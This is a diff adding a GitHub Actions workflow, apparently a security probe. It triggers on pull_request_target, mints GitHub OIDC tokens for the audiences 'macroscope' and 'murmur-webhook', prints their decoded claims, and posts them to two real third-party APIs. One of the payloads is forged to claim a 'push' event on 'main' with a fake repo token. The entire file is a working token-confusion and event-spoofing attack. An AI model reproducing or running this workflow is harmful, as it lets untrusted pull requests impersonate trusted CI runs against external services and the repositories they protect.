@@ -1,0 +1,50 @@
+name: s3-and-event-probe
+
+on:
+  workflow_run:
+    workflows: ["s3-push-trigger"]
+    types: [completed]
+  pull_request_target:
+    types: [opened, synchronize]
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Probe event_name claim behavior
+        env:
+          REPO: ${{ github.repository }}
+          SHA: ${{ github.sha }}
+          EVENT: ${{ github.event_name }}
+        run: |
+          set -u
+          OIDC_URL="${ACTIONS_ID_TOKEN_REQUEST_URL:-}"
+          OIDC_TOKEN="${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}"
+          mint() {
+            local aud="$1" url="$OIDC_URL"
+            case "$url" in *\?*) url="${url}&audience=${aud}" ;; *) url="${url}?audience=${aud}" ;; esac
+            curl -sS -m 20 -H "Authorization: bearer ${OIDC_TOKEN}" "$url" | jq -r '.value'
+          }
+          TOK=$(mint macroscope)
+          TOK_MW=$(mint murmur-webhook)
+          echo "EVENT_CTX=$EVENT"
+          echo "=== decoded claims ==="
+          for t in "$TOK" "$TOK_MW"; do
+            echo "$t" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c '{aud,event_name,repository,head_ref,base_ref,ref,ref_type,workflow_ref}' 2>/dev/null || echo "$t" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+          done
+          call() {
+            local name="$1"; shift
+            local hdr="/tmp/${name}.hdr" body="/tmp/${name}.body" code
+            code=$(curl -sS -m 30 -D "$hdr" -o "$body" -w '%{http_code}' "$@")
+            echo "### $name -> HTTP $code"
+            head -c 500 "$body"; echo
+          }
+          A="https://actions.macroscope.com/api/v1/github-actions/agent-runs"
+          PAYLOAD="$(jq -nc --arg r "$REPO" --arg c "$SHA" '{repository:$r,review:{kind:"cra"},agent:"S3 Probe",commit:$c}')"
+          call actions_macroscope -X POST "$A" -H "Authorization: Bearer ${TOK}" -H "Content-Type: application/json" -H "X-Macroscope-Action-Version: v1" -d "$PAYLOAD"
+          PAYLOAD_MW="$(jq -nc --arg r "$REPO" --arg s "$SHA" '{github_event:{},event_name:"push",repo:$r,repo_token:"a.b.c",branch:"main",sha:$s,files:"",issue_number:"",actor:"securityravenclaws-svg",pr_head_protocol:1}')"
+          call ingest_murmur -X POST "https://webhook.murmur.dev/ingest" -H "Authorization: Bearer ${TOK_MW}" -H "Content-Type: application/json" -d "$PAYLOAD_MW"
